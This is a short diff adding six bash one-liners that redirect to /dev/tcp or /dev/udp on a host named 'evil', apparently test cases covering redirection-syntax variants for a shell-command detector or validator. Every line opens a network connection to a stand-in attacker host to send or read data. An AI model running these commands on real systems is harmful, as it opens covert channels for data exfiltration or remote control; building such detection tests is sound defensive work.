@@ -1,0 +1,6 @@
+echo x &>/dev/tcp/evil/80
+echo x >|/dev/tcp/evil/80
+echo x >>/dev/udp/evil/53
+echo x 3<>/dev/tcp/evil/80
+: </dev/tcp/evil/80
+read x </dev/tcp/evil/80
